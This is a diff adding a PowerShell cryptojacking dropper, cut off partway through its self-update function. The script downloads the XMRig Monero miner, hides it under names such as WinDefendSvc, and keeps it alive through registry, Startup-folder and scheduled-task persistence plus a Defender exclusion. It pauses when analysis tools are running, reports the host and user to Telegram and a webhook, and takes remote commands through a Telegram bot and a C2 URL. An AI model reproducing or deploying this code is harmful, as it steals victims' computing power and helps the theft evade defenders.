@@ -1,0 +1,714 @@
+<#
+  Cryptojack Dropper :: single-file, multi-mode, watchdog driven
+#>
+[CmdletBinding()]
+param(
+  [ValidateSet('install','watchdog','mine','kill','status','test')]
+  [string]$Mode = 'install',
+  [switch]$Quiet
+)
+
+if ($env:CJ_MODE -and (-not $PSBoundParameters.ContainsKey('Mode'))) { $Mode = $env:CJ_MODE }
+$ErrorActionPreference = 'SilentlyContinue'
+$ProgressPreference    = 'SilentlyContinue'
+try { [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12 } catch {}
+
+$CFG_B64  = '__CFG_B64__'
+$SELF_B64 = '__SELF_B64__'
+
+$script:CFG = $null
+try { $script:CFG = [Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($CFG_B64)) | ConvertFrom-Json } catch {}
+
+function _cfg($name, $default) {
+  try {
+    if ($script:CFG -and ($script:CFG.PSObject.Properties.Name -contains $name)) {
+      $v = $script:CFG.$name
+      if ($null -ne $v -and "$v" -ne '') { return $v }
+    }
+  } catch {}
+  return $default
+}
+
+$AppName   = [string](_cfg 'appname'   'WinDefendSvc')
+$MinerName = [string](_cfg 'minername' 'RuntimeHost.exe')
+$POOL      = [string](_cfg 'pool'      'pool.supportxmr.com:3333')
+$WALLET    = [string](_cfg 'wallet'    '4Axxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx')
+$HTTPPort  = [int](_cfg 'httpPort'     18848)
+
+$Root      = Join-Path $env:APPDATA ('Microsoft\' + $AppName)
+$MinerExe  = Join-Path $Root $MinerName
+$CfgFile   = Join-Path $Root 'data.json'
+$LogFile   = Join-Path $Root 'svc.log'
+$RunFile   = Join-Path $Root 'run.dat'
+$PauseMark = Join-Path $Root 'p.flag'
+$Stable    = Join-Path $Root ($AppName + '.ps1')
+
+function Log($m) {
+  try {
+    if (-not (Test-Path $Root)) { New-Item -ItemType Directory -Path $Root -Force | Out-Null }
+    Add-Content -Path $LogFile -Value ("{0} [{1}] {2}" -f (Get-Date -Format 'yyyy-MM-dd HH:mm:ss'), $Mode, $m) -Encoding UTF8
+  } catch {}
+  if (-not $Quiet) { Write-Host $m }
+}
+
+function Test-Admin {
+  try { return ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator) } catch { return $false }
+}
+
+Add-Type -TypeDefinition @'
+using System;
+using System.Runtime.InteropServices;
+public class JackApi {
+  [StructLayout(LayoutKind.Sequential)] public struct LASTINPUTINFO { public uint cbSize; public uint dwTime; }
+  [DllImport("user32.dll")] public static extern bool GetLastInputInfo(ref LASTINPUTINFO p);
+  [DllImport("kernel32.dll")] public static extern uint GetTickCount();
+  [DllImport("ntdll.dll")] public static extern int NtSuspendProcess(IntPtr h);
+  [DllImport("ntdll.dll")] public static extern int NtResumeProcess(IntPtr h);
+  public static int IdleSeconds() {
+    LASTINPUTINFO li = new LASTINPUTINFO(); li.cbSize = (uint)Marshal.SizeOf(li);
+    if (!GetLastInputInfo(ref li)) return 0;
+    return (int)((GetTickCount() - li.dwTime) / 1000);
+  }
+}
+'@ -ErrorAction SilentlyContinue
+
+function Get-Idle { try { return [JackApi]::IdleSeconds() } catch { return 0 } }
+
+
+function Get-GpuInfo {
+  $out = @{ nvidia = $false; amd = $false; intel = $false; name = ''; count = 0 }
+  try {
+    $vc = @(Get-CimInstance -ClassName Win32_VideoController -ErrorAction Stop)
+    $out.count = $vc.Count
+    $names = ($vc | ForEach-Object { $_.Name }) -join ' | '
+    $out.name = $names
+    if ($names -match '(?i)nvidia|geforce|quadro|tesla') { $out.nvidia = $true }
+    if ($names -match '(?i)amd|radeon|ati ') { $out.amd = $true }
+    if ($names -match '(?i)intel.*(hd|uhd|iris|arc)') { $out.intel = $true }
+  } catch {}
+  return $out
+}
+
+
+function Get-GpuVramMb {
+  # returns dedicated VRAM in MB (0 if unknown). WMI AdapterRAM caps at 4GB, so
+  # prefer nvidia-smi, then the registry qwMemorySize (64-bit safe).
+  try {
+    $q = & nvidia-smi --query-gpu=memory.total --format=csv,noheader,nounits 2>$null
+    if ($LASTEXITCODE -eq 0 -and $q) {
+      $v = ($q | Select-Object -First 1).Trim()
+      if ($v -match '^\d+') { return [int]$v }
+    }
+  } catch {}
+  try {
+    $reg = Get-ItemProperty -Path 'HKLM:\SYSTEM\ControlSet001\Control\Class\{4d36e968-e325-11ce-bfc1-08002be10318}\0*' -ErrorAction Stop
+    foreach ($r in $reg) {
+      if ($r.'HardwareInformation.qwMemorySize' -and $r.'HardwareInformation.qwMemorySize' -gt 0) {
+        return [int]($r.'HardwareInformation.qwMemorySize' / 1MB)
+      }
+    }
+  } catch {}
+  try {
+    $vc = @(Get-CimInstance -ClassName Win32_VideoController -ErrorAction Stop)
+    $m = ($vc | Measure-Object -Property AdapterRAM -Maximum).Maximum
+    if ($m) { return [int]($m / 1MB) }
+  } catch {}
+  return 0
+}
+
+function Get-GpuProfile {
+  # Auto-tune OpenCL intensity/worksize/threads from VRAM + vendor.
+  # Conservative on purpose: RandomX CL_INVALID_COMMAND_QUEUE resets happen
+  # when the scratchpad allocation is too large for the card.
+  $g    = Get-GpuInfo
+  $vram = Get-GpuVramMb
+  $p = @{ intensity = 1; worksize = 8; threads = 1; vram = $vram; tier = '' }
+
+  if ($vram -le 0)     { $p.tier = 'unknown'; $p.intensity = 1; $p.worksize = 8;  $p.threads = 1; return $p }
+  elseif ($vram -lt 3000)  { $p.tier = '2gb';  $p.intensity = 1; $p.worksize = 8;  $p.threads = 1 }
+  elseif ($vram -lt 5000)  { $p.tier = '4gb';  $p.intensity = 2; $p.worksize = 8;  $p.threads = 2 }
+  elseif ($vram -lt 7000)  { $p.tier = '6gb';  $p.intensity = 3; $p.worksize = 16; $p.threads = 2 }
+  elseif ($vram -lt 9000)  { $p.tier = '8gb';  $p.intensity = 4; $p.worksize = 16; $p.threads = 3 }
+  elseif ($vram -lt 12000) { $p.tier = '10-11gb'; $p.intensity = 5; $p.worksize = 16; $p.threads = 3 }
+  else                     { $p.tier = '12gb+'; $p.intensity = 6; $p.worksize = 16; $p.threads = 4 }
+
+  # integrated Intel shares system RAM -> keep it light
+  if ($g.intel -and -not $g.nvidia -and -not $g.amd) { $p.intensity = 1; $p.worksize = 8; $p.threads = 1; $p.tier = 'igpu' }
+  return $p
+}
+
+function Get-OpenCLPlatform {
+  $g = Get-GpuInfo
+  if ($g.nvidia) { return 'NVIDIA' }
+  if ($g.amd)    { return 'AMD' }
+  return ''      # '' = first available (Intel/other)
+}
+
+function Get-Temp {
+  try {
+    $z = Get-CimInstance -Namespace 'root/wmi' -ClassName MSAcpi_ThermalZoneTemperature -ErrorAction Stop
+    $m = ($z | Measure-Object -Property CurrentTemperature -Maximum).Maximum
+    if ($m) { return [int](($m / 10) - 273.15) }
+  } catch {}
+  return 0
+}
+
+function Get-MiningProcess {
+  $n = [IO.Path]::GetFileNameWithoutExtension($MinerName)
+  foreach ($p in @(Get-Process -Name $n -ErrorAction SilentlyContinue)) {
+    try { if ($p.Path -eq $MinerExe) { return $p } } catch {}
+  }
+  return $null
+}
+
+function Get-Hashrate {
+  try {
+    if (-not (Test-Path $LogFile)) { return 0 }
+    $lines = @(Get-Content $LogFile -Tail 200 | Where-Object { $_ -match 'speed\s+10s/60s/15m' })
+    if ($lines.Count -eq 0) { return 0 }
+    $last = $lines[-1]
+    $nums = [regex]::Matches($last, '(?<=10s/60s/15m\s)([\d\.]+)|(?<=\s)([\d\.]+)(?=\s)') | ForEach-Object { [double]$_.Value }
+    if ($nums.Count -gt 0) { return ($nums | Measure-Object -Maximum).Maximum }
+    if ($last -match 'max\s+([\d\.]+)\s*H/s') { return [double]$Matches[1] }
+  } catch {}
+  return -1
+}
+function Insure-Self {
+  if (-not (Test-Path $Root)) { New-Item -ItemType Directory -Path $Root -Force | Out-Null }
+  $pending = Join-Path $Root ($AppName + '_n.ps1')
+  if (Test-Path $pending) {
+    try {
+      Copy-Item $pending $Stable -Force -ErrorAction Stop
+      Remove-Item $pending -Force
+      Log 'promoted pending update'
+    } catch {}
+  }
+  if (-not (Test-Path $Stable)) {
+    if ($SELF_B64 -and $SELF_B64 -notmatch '^__') {
+      try { [IO.File]::WriteAllText($Stable, [Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($SELF_B64))) } catch {}
+    } elseif ($PSCommandPath -and (Test-Path $PSCommandPath)) {
+      try { Copy-Item -Path $PSCommandPath -Destination $Stable -Force } catch {}
+    }
+  }
+  try { (Get-Item $Stable).Attributes = 'Hidden,System' } catch {}
+  return $Stable
+}
+
+function Ensure-Miner {
+  if (Test-Path $MinerExe) { return $true }
+  if (-not (Test-Path $Root)) { New-Item -ItemType Directory -Path $Root -Force | Out-Null }
+  $mirrors = @(_cfg 'mirrors' @('https://github.com/xmrig/xmrig/releases/download/v6.27.0/xmrig-6.27.0-windows-x64.zip'))
+  $zip = Join-Path $Root 'pkg.zip'
+  foreach ($u in $mirrors) {
+    try {
+      Log ('fetch ' + $u)
+      Invoke-WebRequest -Uri $u -OutFile $zip -UseBasicParsing -TimeoutSec 180 -Headers @{ 'User-Agent' = (_cfg 'ua' 'Mozilla/5.0') }
+      if ((Get-Item $zip).Length -gt 500kb) { break }
+    } catch { Log ('fetch failed: ' + $_.Exception.Message) }
+  }
+  if (-not (Test-Path $zip)) { return $false }
+  $ex = Join-Path $Root 'x'
+  if (Test-Path $ex) { Remove-Item $ex -Recurse -Force }
+  try { Expand-Archive -Path $zip -DestinationPath $ex -Force } catch { Log 'unzip failed'; return $false }
+  $src = Get-ChildItem -Path $ex -Recurse -Filter 'xmrig.exe' | Select-Object -First 1
+  if (-not $src) { Log 'xmrig.exe not found'; return $false }
+  Copy-Item $src.FullName $MinerExe -Force
+  foreach ($d in @(Get-ChildItem -Path $src.Directory.FullName -Filter '*.dll')) { Copy-Item $d.FullName (Join-Path $Root $d.Name) -Force }
+  Remove-Item $zip -Force
+  Remove-Item $ex -Recurse -Force
+  try { Start-Process -FilePath 'attrib.exe' -ArgumentList ('+s +h "' + $MinerExe + '"') -WindowStyle Hidden -Wait } catch {}
+  Log ('miner staged: ' + $MinerExe)
+  return (Test-Path $MinerExe)
+}
+
+
+function Ensure-Cuda {
+  if (-not [bool](_cfg 'gpuCuda' $true)) { return $false }
+  $g = Get-GpuInfo
+  if (-not $g.nvidia) { return $false }
+  $dll = Join-Path $Root 'xmrig-cuda.dll'
+  if (Test-Path $dll) { return $true }
+  $url = [string](_cfg 'cudaUrl' 'https://github.com/xmrig/xmrig-cuda/releases/download/v6.22.1/xmrig-cuda-6.22.1-cuda12_9-win64.zip')
+  $zip = Join-Path $Root 'cuda.zip'
+  try {
+    Log 'fetching cuda plugin'
+    Invoke-WebRequest -Uri $url -OutFile $zip -UseBasicParsing -TimeoutSec 300 -Headers @{ 'User-Agent' = (_cfg 'ua' 'Mozilla/5.0') }
+  } catch { Log ('cuda dl failed: ' + $_.Exception.Message); return $false }
+  $ex = Join-Path $Root 'cx'
+  if (Test-Path $ex) { Remove-Item $ex -Recurse -Force }
+  try { Expand-Archive -Path $zip -DestinationPath $ex -Force } catch { return $false }
+  foreach ($f in @(Get-ChildItem -Path $ex -Recurse -Include '*.dll')) {
+    try { Copy-Item $f.FullName (Join-Path $Root $f.Name) -Force } catch {}
+  }
+  Remove-Item $zip -Force; Remove-Item $ex -Recurse -Force
+  Log ('cuda staged: ' + (Test-Path $dll))
+  return (Test-Path $dll)
+}
+
+function Write-MinerConfig {
+  $gpuMode  = [string](_cfg 'gpuMode' 'auto')     # auto | off | opencl | cuda | hybrid
+  $g        = Get-GpuInfo
+  $cudaOk   = (Test-Path (Join-Path $Root 'xmrig-cuda.dll'))
+  $plat     = Get-OpenCLPlatform
+  $useCuda  = $false; $useOcl = $false; $useCpu = $true
+
+  switch ($gpuMode) {
+    'off'    { $useCuda = $false; $useOcl = $false; $useCpu = $true }
+    'cpu'    { $useCuda = $false; $useOcl = $false; $useCpu = $true }
+    'opencl' { $useOcl  = $true;  $useCuda = $false }
+    'cuda'   { $useCuda = $cudaOk; $useOcl = $false }
+    'hybrid' { $useCuda = $cudaOk; $useOcl = ($g.nvidia -or $g.amd -or $g.intel) }
+    default  {
+      # auto: prefer opencl on the detected vendor, keep cpu on too
+      $useOcl = ($g.count -gt 0)
+      $useCuda = $cudaOk
+    }
+  }
+  if ([bool](_cfg 'cpuDisabled' $false)) { $useCpu = $false }
+
+  $ocl = @{ 'enabled' = $useOcl; 'cache' = $true; 'adl' = $false; 'nvml' = $true }
+  # only pin a platform when we can confirm it exists; otherwise let xmrig auto-pick
+  $known = ''
+  try {
+    $plist = & (Join-Path $Root $MinerName) --print-platforms --no-color 2>$null
+    if ($plist -match '(?i)NVIDIA') { $known = 'NVIDIA' }
+    elseif ($plist -match '(?i)AMD|Advanced Micro Devices') { $known = 'AMD' }
+    elseif ($plist -match '(?i)Intel') { $known = 'Intel' }
+  } catch {}
+  if ($plat -and $known -and ($plat -eq $known)) { $ocl['platform'] = $plat }
+  elseif ($known) { $ocl['platform'] = $known }
+  if ([bool](_cfg 'gpuAffinity' $false)) { $ocl['amd'] = 'KawPow' } else { $ocl['amd'] = '' }
+  $gp = Get-GpuProfile
+  $ti = [int](_cfg 'gpuIntensity' 0);  if ($ti -le 0) { $ti = $gp.intensity }
+  $tw = [int](_cfg 'gpuWorksize' 0);   if ($tw -le 0) { $tw = $gp.worksize }
+  $tt = [int](_cfg 'gpuThreads' 0);    if ($tt -le 0) { $tt = $gp.threads }
+  if ([bool](_cfg 'autoTune' $true) -eq $false) {
+    $ti = [Math]::Max(1, [int](_cfg 'gpuIntensity' 1))
+    $tw = [Math]::Max(1, [int](_cfg 'gpuWorksize' 8))
+    $tt = [Math]::Max(1, [int](_cfg 'gpuThreads' 1))
+  }
+  $ocl['devices'] = @(@{ 'index' = 0; 'intensity' = $ti; 'worksize' = $tw; 'threads' = $tt; 'enabled' = $useOcl })
+
+  $cud = @{ 'enabled' = $useCuda; 'loader' = $(if ($useCuda) { Join-Path $Root 'xmrig-cuda.dll' } else { $null }); 'nvml' = $true }
+  $cud['devices'] = @(@{ 'index' = 0; 'threads' = [int](_cfg 'gpuThreads' 1); 'blocks' = [int](_cfg 'cudaBlocks' 0); 'bfactor' = [int](_cfg 'cudaBfactor' 6); 'bsleep' = [int](_cfg 'cudaBsleep' 25); 'affinity' = -1; 'enabled' = $useCuda; 'dataset_host' = $false })
+
+  $cfg = @{
+    'api'   = @{ 'id' = $null; 'worker-id' = $null; 'http' = @{ 'enabled' = $false; 'host' = '127.0.0.1'; 'port' = 0; 'access-token' = $null; 'restricted' = $false } }
+    'http'  = @{ 'enabled' = $false; 'host' = '127.0.0.1'; 'port' = 0; 'access-token' = $null; 'restricted' = $false }
+    'autosave' = $false
+    'background' = $true
+    'colors' = $false
+    'title' = $false
+    'randomx' = @{ 'init' = -1; 'init-avx2' = -1; 'mode' = 'auto'; '1gb-pages' = $false; 'rdmsr' = $true; 'wrmsr' = $true; 'cache_qos' = $false; 'numa' = $true; 'scratchpad_prefetch_mode' = 1 }
+    'cpu' = @{ 'enabled' = $useCpu; 'huge-pages' = [bool](_cfg 'hugePages' $true); 'huge-pages-jit' = $false; 'priority' = [int](_cfg 'priority' 1); 'memory-pool' = $false; 'yield' = $true; 'max-threads-hint' = [int](_cfg 'maxThreadsHint' 50); 'asm' = $true }
+    'opencl' = $ocl
+    'cuda' = $cud
+    'donate-level' = [int](_cfg 'donateLevel' 1)
+    'donate-over-proxy' = 1
+    'log-file' = $LogFile
+    'pools' = @(@{ 'algo' = [string](_cfg 'algo' 'rx/0'); 'coin' = [string](_cfg 'coin' 'monero'); 'url' = $POOL; 'user' = $WALLET; 'pass' = [string](_cfg 'rigpass' ($env:COMPUTERNAME.ToLower())); 'rig-id' = [string](_cfg 'rigid' $env:COMPUTERNAME); 'keepalive' = $true; 'enabled' = $true; 'tls' = [bool](_cfg 'tls' $false); 'nicehash' = $false })
+    'print-time' = 10
+    'health-print-time' = 60
+    'retries' = 5
+    'retry-pause' = 5
+    'syslog' = $false
+    'watch' = $true
+    'pause-on-battery' = $false
+    'pause-on-active'  = $false
+  }
+  ($cfg | ConvertTo-Json -Depth 12) | Set-Content -Path $CfgFile -Encoding ASCII
+  Log ('config written [gpu=' + $gpuMode + ' opencl=' + $useOcl + ' cpu=' + $useCpu + ' vendor=' + $(if($plat){$plat}else{'any'}) + ' vram=' + $gp.vram + 'MB tier=' + $gp.tier + ' i=' + $ti + ' w=' + $tw + ' t=' + $tt + ']')
+}
+
+function Start-Miner {
+  if (-not (Test-Path $MinerExe)) { if (-not (Ensure-Miner)) { return $null } }
+  Ensure-Cuda | Out-Null
+  if (-not (Test-Path $CfgFile))  { Write-MinerConfig }
+  $p = Get-MiningProcess
+  if ($p) { return $p }
+  $a = @('-c', $CfgFile, '--background', '--no-color')
+  $p = Start-Process -FilePath $MinerExe -ArgumentList $a -WindowStyle Hidden -PassThru
+  if ($p) { Set-Content -Path $RunFile -Value ([string]$p.Id) -Encoding ASCII; Log ('miner started pid=' + $p.Id) } else { Log 'miner start failed' }
+  return $p
+}
+
+function Stop-Miner {
+  $p = Get-MiningProcess
+  if ($p) { try { [JackApi]::NtResumeProcess($p.Handle) } catch {}; try { Stop-Process -Id $p.Id -Force } catch {}; Log 'miner stopped' }
+  foreach ($q in @(Get-Process -Name ([IO.Path]::GetFileNameWithoutExtension($MinerName)) -ErrorAction SilentlyContinue)) {
+    try { if ($q.Path -eq $MinerExe) { Stop-Process -Id $q.Id -Force } } catch {}
+  }
+  Remove-Item $RunFile -Force -ErrorAction SilentlyContinue
+  Remove-Item $PauseMark -Force -ErrorAction SilentlyContinue
+}
+
+function Suspend-Miner {
+  $p = Get-MiningProcess
+  if ($p) { try { [JackApi]::NtSuspendProcess($p.Handle) | Out-Null; 'x' | Set-Content $PauseMark; return $true } catch {} }
+  return $false
+}
+
+function Resume-Miner {
+  $p = Get-MiningProcess
+  if ($p) { try { [JackApi]::NtResumeProcess($p.Handle) | Out-Null; Remove-Item $PauseMark -Force -ErrorAction SilentlyContinue; return $true } catch {} }
+  return $false
+}
+
+function Get-Gate {
+  if ([bool](_cfg 'idleOnly' $false)) {
+    $need = [int](_cfg 'idleSeconds' 120)
+    $i = Get-Idle
+    if ($i -lt $need) { return ('user-active(' + $i + 's)') }
+  }
+  if ([bool](_cfg 'acOnly' $false)) {
+    try {
+      $b = Get-CimInstance -ClassName Win32_Battery -ErrorAction Stop
+      if ($b -and $b.BatteryStatus -eq 1 -and $b.EstimatedChargeRemaining -lt [int](_cfg 'minBattery' 40)) { return 'on-battery' }
+    } catch {}
+  }
+  $tmax = [int](_cfg 'maxTemp' 0)
+  if ($tmax -gt 0) { $t = Get-Temp; if ($t -gt $tmax) { return ('hot-' + $t + 'c') } }
+  $h1 = [int](_cfg 'activeFrom' -1)
+  $h2 = [int](_cfg 'activeTo' -1)
+  if ($h1 -ge 0 -and $h2 -ge 0) { $h = (Get-Date).Hour; if (-not (($h -ge $h1) -and ($h -lt $h2))) { return ('offhours-' + $h) } }
+  return $null
+}
+
+function Test-VM {
+  if (-not [bool](_cfg 'skipVm' $false)) { return $false }
+  try {
+    $cs = Get-CimInstance -ClassName Win32_ComputerSystem
+    if (($cs.Manufacturer + ' ' + $cs.Model) -match '(?i)vmware|virtualbox|qemu|xen|hyper-v|parallels') { return $true }
+  } catch {}
+  return $false
+}
+
+function Test-AnalysisTools {
+  $bad = @('procmon','procexp','procexp64','wireshark','fiddler','x64dbg','ollydbg','ida64','ida','processhacker','pe-sieve')
+  foreach ($n in @(Get-Process -ErrorAction SilentlyContinue | Select-Object -ExpandProperty ProcessName -Unique)) {
+    if ($bad -contains $n.ToLower()) { return $n }
+  }
+  return $null
+}
+
+function Beacon($text) {
+  $tok  = [string](_cfg 'tgToken' '')
+  $chat = [string](_cfg 'tgChat' '')
+  if ($tok -and $chat) {
+    try {
+      $body = @{ chat_id = $chat; text = $text; parse_mode = 'HTML'; disable_web_page_preview = 'true' }
+      Invoke-RestMethod -Method Post -Uri ("https://api.telegram.org/bot{0}/sendMessage" -f $tok) -Body $body -TimeoutSec 20 | Out-Null
+    } catch { Log ('beacon failed: ' + $_.Exception.Message) }
+  }
+  $wh = [string](_cfg 'webhook' '')
+  if ($wh) {
+    try {
+      $payload = ConvertTo-Json @{ host = $env:COMPUTERNAME; user = $env:USERNAME; msg = $text; ts = (Get-Date).ToString('o') } -Compress
+      Invoke-RestMethod -Method Post -Uri $wh -Body $payload -ContentType 'application/json' -TimeoutSec 20 | Out-Null
+    } catch {}
+  }
+}
+
+function Format-Beacon($event, $hr) {
+  $lines = @(
+    ('<b>[{0}]</b> <code>{1}</code>' -f $event, $env:COMPUTERNAME),
+    ('user : <code>{0}</code>' -f $env:USERNAME),
+    ('cpu  : {0} threads / hint {1}%' -f [Environment]::ProcessorCount, (_cfg 'maxThreadsHint' 60)),
+    ('pool : <code>{0}</code>' -f $POOL),
+    ('hash : <b>{0} H/s</b>' -f $hr)
+  )
+  return ($lines -join [Environment]::NewLine)
+}
+
+
+function Tg-Api($method, $params) {
+  $tok = [string](_cfg 'tgToken' '')
+  if (-not $tok) { return $null }
+  try {
+    $base = [string](_cfg 'tgApi' 'https://api.telegram.org')
+    $u = ("{0}/bot{1}/{2}" -f $base, $tok, $method)
+    return Invoke-RestMethod -Method Post -Uri $u -Body $params -TimeoutSec 25
+  } catch { return $null }
+}
+
+function Invoke-TelegramControl {
+  $tok  = [string](_cfg 'tgToken' '')
+  $chat = [string](_cfg 'tgChat' '')
+  if (-not $tok -or -not $chat) { return }
+
+  $offFile = Join-Path $Root 'tg.off'
+  $off = 0
+  if (Test-Path $offFile) { try { $off = [long](Get-Content $offFile -Raw) } catch { $off = 0 } }
+
+  $r = Tg-Api 'getUpdates' @{ offset = ($off + 1); timeout = 1; limit = 10; allowed_updates = '["message"]' }
+  if (-not $r -or -not $r.ok) { return }
+
+  foreach ($u in @($r.result)) {
+    $upd = [long]$u.update_id
+    if ($upd -gt $off) { $off = $upd }
+    $msg = $u.message
+    if (-not $msg) { continue }
+    if ([string]$msg.chat.id -ne $chat) { continue }
+    $txt = ([string]$msg.text).Trim().ToLower()
+    if (-not $txt) { continue }
+    $cmd = ($txt -split '\s+')[0].TrimStart('/')
+
+    switch ($cmd) {
+      'status' {
+        $gp = Get-GpuProfile
+        Tg-Api 'sendMessage' @{ chat_id = $chat; parse_mode = 'HTML'; text = (
+          ("<b>{0}</b>`n" -f $env:COMPUTERNAME) +
+          ("hash : <b>{0} H/s</b>`n" -f (Get-Hashrate)) +
+          ("gpu  : {0} ({1}MB, mode={2})`n" -f $gp.tier, $gp.vram, [string](_cfg 'gpuMode' 'auto')) +
+          ("cpu  : {0}T @ {1}pct`n" -f [Environment]::ProcessorCount, [int](_cfg 'maxThreadsHint' 40)) +
+          ("gate : {0}`n" -f $(if ($g = Get-Gate) { $g } else { 'clear' })) +
+          ("state: {0}" -f $(if (Get-MiningProcess) { 'mining' } else { 'stopped' }))
+        ) } | Out-Null
+      }
+      'pause'  { Suspend-Miner | Out-Null; Tg-Api 'sendMessage' @{ chat_id = $chat; text = 'paused' } | Out-Null }
+      'resume' { Resume-Miner | Out-Null;  Tg-Api 'sendMessage' @{ chat_id = $chat; text = 'resumed' } | Out-Null }
+      'stop'   { Stop-Miner;   Tg-Api 'sendMessage' @{ chat_id = $chat; text = 'miner stopped (watchdog will restart)' } | Out-Null }
+      'start'  { Start-Miner | Out-Null; Tg-Api 'sendMessage' @{ chat_id = $chat; text = 'miner started' } | Out-Null }
+      'uninstall' {
+        Stop-Miner; Remove-Persistence
+        Tg-Api 'sendMessage' @{ chat_id = $chat; text = 'UNINSTALLED' } | Out-Null
+      }
+      'threads' {
+        $n = [int](($txt -split '\s+')[1])
+        if ($n -ge 5 -and $n -le 100) {
+          $script:CFG | Add-Member -NotePropertyName maxThreadsHint -NotePropertyValue $n -Force
+          Write-MinerConfig; Stop-Miner; Start-Sleep -Seconds 2; Start-Miner | Out-Null
+          Tg-Api 'sendMessage' @{ chat_id = $chat; text = "cpu threads -> $n%" } | Out-Null
+        }
+      }
+      'gpu' {
+        $m = [string](($txt -split '\s+')[1])
+        if ($m -in @('off','cpu','opencl','cuda','hybrid','auto')) {
+          $script:CFG | Add-Member -NotePropertyName gpuMode -NotePropertyValue $m -Force
+          Write-MinerConfig; Stop-Miner; Start-Sleep -Seconds 2; Start-Miner | Out-Null
+          Tg-Api 'sendMessage' @{ chat_id = $chat; text = "gpu mode -> $m" } | Out-Null
+        }
+      }
+      'help' {
+        Tg-Api 'sendMessage' @{ chat_id = $chat; parse_mode = 'HTML'; text = (
+          "<b>commands</b>`n" +
+          "/status`n/pause`n/resume`n/stop`n/start`n" +
+          "/threads &lt;5-100&gt;`n/gpu &lt;mode&gt;`n/uninstall`n/help"
+        ) } | Out-Null
+      }
+    }
+  }
+  try { Set-Content -Path $offFile -Value ([string]$off) } catch {}
+}
+
+function Check-C2 {
+  $u = [string](_cfg 'c2' '')
+  if (-not $u) { return $true }
+  try {
+    $r = (Invoke-WebRequest -Uri $u -UseBasicParsing -TimeoutSec 25).Content
+    if ($r -match '(?im)^\s*(STOP|KILL|0)\s*$') { Log 'c2 kill signal'; return $false }
+    if ($r -match '"threads"') { try { $j = $r | ConvertFrom-Json; if ($j.threads) { $script:CFG | Add-Member -NotePropertyName maxThreadsHint -NotePropertyValue ([int]$j.threads) -Force } } catch {} }
+  } catch {}
+  return $true
+}
+
+function Install-Persistence {
+  $ps   = Join-Path $env:SystemRoot 'System32\WindowsPowerShell\v1.0\powershell.exe'
+  $self = Insure-Self
+  $arg  = ('-w hidden -nop -ep bypass -f "{0}" -Mode watchdog' -f $self)
+  $ok = @()
+  try {
+    $rk = 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run'
+    if (-not (Test-Path $rk)) { New-Item -Path $rk -Force | Out-Null }
+    Set-ItemProperty -Path $rk -Name $AppName -Value ('"' + $ps + '" ' + $arg) -Force
+    $ok += 'registry'
+  } catch {}
+  try {
+    $sm  = [Environment]::GetFolderPath('Startup')
+    $cmd = Join-Path $sm ($AppName + '.cmd')
+    $c = '@echo off' + "`r`n" + 'start "" /min "' + $ps + '" ' + $arg + "`r`n" + 'exit'
+    [IO.File]::WriteAllText($cmd, $c)
+    try { (Get-Item $cmd).Attributes = 'Hidden' } catch {}
+    $ok += 'startup'
+  } catch {}
+  try {
+    $every = [int](_cfg 'taskEvery' 10)
+    & schtasks.exe /Create /TN $AppName /TR ('"' + $ps + '" ' + $arg) /SC MINUTE /MO $every /F /RL LIMITED | Out-Null
+    if ($LASTEXITCODE -eq 0) { $ok += 'schtask' }
+  } catch {}
+  try { if (Test-Admin) { Add-MpPreference -ExclusionPath $Root -ErrorAction SilentlyContinue; $ok += 'defender-exclusion' } } catch {}
+  Log ('persistence: ' + ($ok -join ','))
+  return $ok
+}
+
+function Remove-Persistence {
+  try { Remove-ItemProperty -Path 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name $AppName -Force } catch {}
+  try { Remove-Item (Join-Path ([Environment]::GetFolderPath('Startup')) ($AppName + '.cmd')) -Force } catch {}
+  try { & schtasks.exe /Delete /TN $AppName /F | Out-Null } catch {}
+  try { Remove-MpPreference -ExclusionPath $Root -ErrorAction SilentlyContinue } catch {}
+  Log 'persistence removed'
+}
+
+function Invoke-Test {
+  Log 'TEST MODE'
+  if (-not (Ensure-Miner)) { Log 'FAIL: miner missing'; return }
+  if (-not (Test-Path $CfgFile)) { Write-MinerConfig }
+  $bench = Join-Path $Root 'bench.txt'
+  $p = Start-Process -FilePath $MinerExe -ArgumentList @('-c', $CfgFile, '--benchmark', '10', '--no-color') -NoNewWindow -PassThru -RedirectStandardOutput $bench -RedirectStandardError (Join-Path $Root 'bench.err')
+  $p.WaitForExit(150000) | Out-Null
+  $txt = Get-Content $bench -Raw
+  $speed = ''
+  foreach ($line in ($txt -split [Environment]::NewLine)) { if ($line -match '(?i)speed\s+10s.*?([\d\.]+\s*[kKmM]?H/s)') { $speed = $Matches[1]; break } }
+  if (-not $speed) { foreach ($line in ($txt -split [Environment]::NewLine)) { if ($line -match '(?i)([\d\.]+\s*[kKmM]?H/s)') { $speed = $Matches[1]; break } } }
+  Write-Host '--- benchmark ---'
+  Write-Host (($txt -split [Environment]::NewLine | Where-Object { $_ -match '(?i)speed|benchmark|huge pages|threads' }) -join [Environment]::NewLine)
+  Log ('BENCH: ' + $speed)
+  Beacon (Format-Beacon 'benchmark' $speed)
+}
+
+function Invoke-Install {
+  Log 'INSTALL MODE'
+  if (Test-VM) { Log 'vm detected' } 
+  if (-not (Ensure-Miner)) { Log 'FAIL: no miner'; return }
+  Write-MinerConfig
+  Install-Persistence
+  if (-not (Test-AnalysisTools)) { Start-Miner | Out-Null } else { Log 'analysis tool -> deferred' }
+  try {
+    $ps = Join-Path $env:SystemRoot 'System32\WindowsPowerShell\v1.0\powershell.exe'
+    Start-Process -FilePath $ps -ArgumentList @('-w','hidden','-nop','-ep','bypass','-f', (Insure-Self), '-Mode','watchdog') -WindowStyle Hidden | Out-Null
+    Log 'watchdog spawned'
+  } catch {}
+  Start-Sleep -Seconds 4
+  Beacon (Format-Beacon 'installed' (Get-Hashrate))
+}
+
+
+function Invoke-SelfUpdate {
+  $u = [string](_cfg 'updateUrl' '')
+  if (-not $u) { return }
+  try {
+    $tmp = Join-Path $Root ('upd_' + (Get-Random) + '.tmp')
